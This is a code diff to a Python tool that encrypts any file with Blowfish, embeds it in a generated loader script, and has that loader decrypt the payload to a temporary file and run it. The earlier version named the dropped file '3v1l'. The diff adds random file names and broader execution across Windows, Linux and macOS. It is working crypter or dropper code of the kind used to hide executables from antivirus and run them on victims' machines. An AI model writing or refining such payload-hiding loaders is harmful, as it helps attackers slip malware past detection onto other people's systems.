@@ -4,6 +4,10 @@ from Crypto.Util.Padding import pad, unpad
 import base64
 import os
 import sys
+import tempfile
+import subprocess
+from Crypto.Random import get_random_bytes
+
 
 class FileEncryptor:
     def __init__(self, key: bytes):
@@ -12,8 +16,10 @@ class FileEncryptor:
         self.key = key
 
     def encrypt_and_encode(self, file_path: str) -> str:
+        """Reads a file, encrypts it with Blowfish, and returns a base64-encoded string."""
         with open(file_path, 'rb') as f:
             data = f.read()
+
         cipher = Blowfish.new(self.key, Blowfish.MODE_CBC)
         ct_bytes = cipher.encrypt(pad(data, Blowfish.block_size))
         iv = cipher.iv
@@ -22,6 +28,7 @@ class FileEncryptor:
         return encoded
 
     def generate_loader(self, encoded_data: str, extension: str, output_path: str):
+        """Generates a Python loader script to decrypt and run the file."""
         loader_code = f"""
 import base64
 from Crypto.Cipher import Blowfish
@@ -37,26 +44,42 @@ def main():
     encoded = \"\"\"{encoded_data}\"\"\"
     encrypted = base64.b64decode(encoded)
     iv = encrypted[:8]
-    ct = encrypted[8:]
-    cipher = Blowfish.new(key, Blowfish.MODE_CBC, iv)
-    data = unpad(cipher.decrypt(ct), Blowfish.block_size)
+    cipher = Blowfish.new(key, Blowfish.MODE_CBC, iv=iv)
+    decrypted = unpad(cipher.decrypt(encrypted[8:]), Blowfish.block_size)
 
     temp_dir = tempfile.gettempdir()
-    output_file = os.path.join(temp_dir, "3v1l.{extension}")
+    # Use a unique temporary file name to avoid conflicts
+    temp_file_path = os.path.join(temp_dir, os.urandom(8).hex() + '.' + '{extension}')
 
-    with open(output_file, "wb") as f:
-        f.write(data)
+    with open(temp_file_path, 'wb') as f:
+        f.write(decrypted)
 
-    # Try to execute only if it's an executable
-    if sys.platform == "win32" and output_file.endswith('.exe'):
-        os.startfile(output_file)
-    elif output_file.endswith('.sh'):
-        os.chmod(output_file, 0o755)
-        subprocess.Popen(["/bin/bash", output_file])
-    elif output_file.endswith('.py'):
-        subprocess.Popen([sys.executable, output_file])
-    else:
-        print(f"File written to {{output_file}}")
+    print(f"[*] Executing {{temp_file_path}}")
+
+    try:
+        # Use platform-specific methods to open/execute the file
+        if '{extension}'.lower() == 'py':
+            # Execute Python scripts with the Python interpreter
+            subprocess.Popen([sys.executable, temp_file_path])
+        elif sys.platform.startswith('win'):
+            # On Windows, use os.startfile for general files
+            os.startfile(temp_file_path)
+        elif sys.platform.startswith('linux'):
+            # On Linux, use xdg-open for general files
+            subprocess.Popen(['xdg-open', temp_file_path])
+        elif sys.platform.startswith('darwin'):
+            # On macOS, use 'open' for general files
+            subprocess.Popen(['open', temp_file_path])
+        else:
+            # Fallback for other OS or executable files
+            os.chmod(temp_file_path, 0o755)
+            subprocess.Popen([temp_file_path])
+    except Exception as e:
+        print(f"[!] Error executing file: {{e}}")
+    finally:
+        # The temporary file is not deleted immediately because the child process is still using it.
+        # The OS will handle the cleanup of temporary files over time.
+        pass
 
 if __name__ == "__main__":
     main()
@@ -64,11 +87,13 @@ if __name__ == "__main__":
         with open(output_path, 'w') as f:
             f.write(loader_code)
 
+
 def main():
     parser = argparse.ArgumentParser(description="Encrypt a file with Blowfish and generate a Python loader.")
     parser.add_argument("file_path", help="Path to the file to encrypt")
     parser.add_argument("output_loader", help="Path to output the Python loader script")
-    parser.add_argument("-e",  "--extension", help="File extension to use when extracting (e.g., exe, py, sh)", required=False)
+    parser.add_argument("-e", "--extension", help="File extension to use when extracting (e.g., exe, py, sh)",
+                        required=False)
     parser.add_argument("--key", help="Blowfish key (hex string, max 56 bytes)", required=False)
 
     args = parser.parse_args()
@@ -80,18 +105,25 @@ def main():
             print("Invalid hex key format.")
             sys.exit(1)
     else:
-        key = b"DefaultBlowfishKey123"  # 20 bytes
+        # Generate a random key if none is provided
+        key = get_random_bytes(16)
 
     if args.extension:
         extension = args.extension.lstrip(".")
     else:
         _, ext = os.path.splitext(args.file_path)
-        extension = ext.lstrip(".") or "bin"
+        extension = ext.lstrip(".") or "dat"
 
     encryptor = FileEncryptor(key)
-    encoded = encryptor.encrypt_and_encode(args.file_path)
-    encryptor.generate_loader(encoded, extension, args.output_loader)
-    print(f"Loader generated at {args.output_loader}")
+    try:
+        encoded_data = encryptor.encrypt_and_encode(args.file_path)
+        encryptor.generate_loader(encoded_data, extension, args.output_loader)
+        print(f"[*] Loader script '{args.output_loader}' created successfully with extension '.{extension}'.")
+    except FileNotFoundError:
+        print(f"[!] Error: The file '{args.file_path}' was not found.")
+    except Exception as e:
+        print(f"[!] An error occurred: {e}")
+
 
 if __name__ == "__main__":
     main()
